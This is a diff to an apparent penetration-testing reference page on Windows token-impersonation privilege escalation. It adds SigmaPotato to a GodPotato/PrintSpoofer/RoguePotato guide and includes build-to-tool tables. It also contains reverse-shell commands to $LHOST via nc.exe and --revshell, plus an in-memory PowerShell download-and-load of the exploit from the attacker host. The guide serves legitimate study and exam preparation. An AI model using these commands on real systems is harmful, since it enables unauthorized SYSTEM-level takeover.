@@ -692,9 +692,9 @@ REM   DefaultPassword    REG_SZ    &lt;value&gt; = a stored autologon password (
 <pre class="ref-code"><code class="language-cmd">whoami /priv
 whoami /groups
 # Prerequisite checks the tree asks about — run them HERE, before choosing:
-sc query Spooler   # must be running for PrintSpoofer (see 11.6)
+sc query Spooler   # must be running for PrintSpoofer (see 11.8)
 systeminfo | findstr /B /C:"OS Name" /C:"OS Version"   # build decides the family
-# Spooler stopped + SeImpersonate → GodPotato/RoguePotato/SweetPotato, not PrintSpoofer.
+# Spooler stopped + SeImpersonate → GodPotato/SigmaPotato/RoguePotato/SweetPotato, not PrintSpoofer.
 # No usable RPC/service trigger → privilege alone is not enough; move on.
 </code></pre>
 <p>If relevant:</p>
@@ -708,12 +708,14 @@ Service/RPC prerequisites
 Select compatible technique
 </code></pre>
 <p>Know the families:</p>
-<pre class="ref-code"><code class="language-text">GodPotato     — invocations in 11.6 (Windows 2012+, SeImpersonate)
-PrintSpoofer  — invocations in 11.6 (Win10/2016/2019, Spooler running)
-RoguePotato   — invocations in 11.6 (Win10 1809+/2019, OXID resolver)
-JuicyPotato   — invocations in 11.6 (older than Win10 1809, per-build CLSID)
-SweetPotato   — invocations in 11.6 (combined EfsRpc and others)
-# Build → family: 14393 (2016) → PrintSpoofer/Juicy; 17763 (1809) → RoguePotato; 19041–19045 (2004–22H2) → RoguePotato; 20348 (2022) → GodPotato/SweetPotato.
+<pre class="ref-code"><code class="language-text">GodPotato     — invocations below (Windows 2012+, SeImpersonate) — try FIRST, most universal
+SigmaPotato   — invocations below (Win8–11 / Server 2012–2022, SeImpersonate) — GodPotato fork, try SECOND
+PrintSpoofer  — invocations below (Win10/2016/2019, Spooler running)
+RoguePotato   — invocations below (Win10 1809+/2019, OXID resolver)
+JuicyPotato   — invocations below (older than Win10 1809, per-build CLSID)
+SweetPotato   — invocations below (combined EfsRpc and others)
+# Build → family: 14393 (2016) → PrintSpoofer/Juicy; 17763 (1809) → RoguePotato; 19041–19045 (2004–22H2) → RoguePotato; 20348 (2022) → GodPotato/SigmaPotato/SweetPotato.
+# Priority: GodPotato first; SigmaPotato when GodPotato fails, when you want its built-in reverse shell, or when you must run in memory (.NET reflection, no file on disk).
 </code></pre>
 <p>Do not assume one Potato works on every Windows release.</p>
 <span id="ref-13-19-token-impersonation-potato-attacks"></span>
@@ -724,7 +726,8 @@ SweetPotato   — invocations in 11.6 (combined EfsRpc and others)
 <table>
 <thead><tr><th>Tool</th><th>Windows build</th><th>Prerequisite</th></tr></thead>
 <tbody>
-<tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken</td></tr>
+<tr><td>GodPotato</td><td>Windows 2012+</td><td>SeImpersonate / SeAssignPrimaryToken — try first</td></tr>
+<tr><td>SigmaPotato</td><td>Windows 8–11 / Server 2012–2022</td><td>SeImpersonate / SeAssignPrimaryToken; .NET present — GodPotato fork, try second</td></tr>
 <tr><td>PrintSpoofer</td><td>Windows 10 / Server 2016, 2019</td><td>Spooler running; SeImpersonate</td></tr>
 <tr><td>JuicyPotato</td><td>Windows &lt; 10 1809 / Server 2016 and older</td><td>Correct CLSID for the exact OS; SeImpersonate</td></tr>
 <tr><td>RoguePotato</td><td>Windows 10 1809+ / Server 2019</td><td>SeImpersonate; remote OXID resolver reachable</td></tr>
@@ -739,6 +742,16 @@ whoami /priv | findstr "SeImpersonatePrivilege\|SeAssignPrimaryTokenPrivilege"
 .\GodPotato.exe -cmd "cmd /c whoami"
 # Only after whoami proves SYSTEM:
 .\GodPotato.exe -cmd "C:\Users\Public\nc.exe $LHOST $LPORT -e cmd"
+
+# ── SIGMAPOTATO (GodPotato fork — Win8-11 / Server 2012-2022; try when GodPotato fails) ──
+.\SigmaPotato.exe "cmd /c whoami"
+# Only after whoami proves SYSTEM — built-in reverse shell, no nc.exe needed:
+.\SigmaPotato.exe --revshell $LHOST $LPORT
+# In memory instead of on disk (serve SigmaPotato.exe from Kali yourself first, §15.2):
+[System.Reflection.Assembly]::Load((New-Object System.Net.WebClient).DownloadData("http://$LHOST/SigmaPotato.exe"))
+[SigmaPotato]::Main("cmd /c whoami")
+# .NET variant matters: SigmaPotato.exe targets .NET Framework 4.8; SigmaPotatoCore.exe is the older-.NET build.
+# Download from the tylerdotrar/SigmaPotato releases pre-exam and lab-test it — do not fetch tools mid-exam.
 
 # ── PRINTSPOOFER (Windows 10 / Server 2016, 2019) ──
 sc query Spooler    # Must be running
